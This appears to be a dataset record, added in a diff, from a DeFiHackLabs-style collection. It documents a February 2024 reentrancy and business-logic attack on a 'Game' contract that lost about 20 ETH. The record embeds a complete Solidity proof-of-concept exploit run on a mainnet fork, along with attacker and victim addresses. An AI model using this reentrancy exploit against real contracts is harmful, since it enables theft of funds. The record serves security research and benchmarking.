@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240211_game",
+  "slug": "game_swc107reentranc",
+  "vuln_type": "SWC-107-Reentrancy",
+  "protocol_name": "Game",
+  "attack_date": "2024-02-11",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Game - Reentrancy && Business Logic Flaw - Lost: ~20 ETH - Lost: ~20 ETH",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~20 ETH\n// Attacker : https://etherscan.io/address/0x145766a51ae96e69810fe76f6f68fd0e95675a0b\n// Attack Contract : https://etherscan.io/address/0x8d4de2bc1a566b266bd4b387f62c21e15474d12a\n// Vuln Contract : https://etherscan.io/address/0x52d69c67536f55efefe02941868e5e762538dbd6\n// Attack Tx : https://app.blocksec.com/explorer/tx/eth/0x0eb8f8d148508e752d9643ccf49ac4cb0c21cbad346b5bbcf2d06974d31bd5c4\n\n// @Analysis\n// https://twitter.com/AnciliaInc/status/1757533144033739116\n\ninterface IGame {\n    function newBidEtherMin() external view returns (uint256);\n\n    function makeBid() external payable;\n}\n\ncontract ContractTest is Test {\n    IGame private constant Game = IGame(0x52d69c67536f55EfEfe02941868e5e762538dBD6);\n    uint8 private reentrancyCalls;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 19_213_946);\n        vm.label(address(Game), \"Game\");\n    }\n\n    function testExploit() public {\n        // Start with 0.6 Ether balance\n        deal(address(this), 0.6 ether);\n        emit log_named_decimal_uint(\"Exploiter ETH balance before attack\", address(this).balance, 18);\n\n        // Following amount will be returned multiple times in receive() function when exploiter make the bad bid\n        uint256 bid = (address(this).balance * 49) / 100;\n        Game.makeBid{value: bid}();\n\n        makeBadBid();\n\n        emit log_named_decimal_uint(\"Exploiter ETH balance after attack\", address(this).balance, 18);\n    }\n\n    receive() external payable {\n        if (reentrancyCalls <= 109) {\n            ++reentrancyCalls;\n            makeBadBid();\n        } else {\n            return;\n        }\n    }\n\n    function makeBadBid() internal {\n        // newBidEtherMin() has logic error and thanks to this exploiter can bypass the require statement in makeBid()\n        // require(msg.value > newBidEtherMin(), \"bid is too low\");\n        uint256 badBid = Game.newBidEtherMin() + 1; // +1 because \"bid is too low\"\n        Game.makeBid{value: badBid}();\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-02/Game_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~20 ETH"
+  }
+}
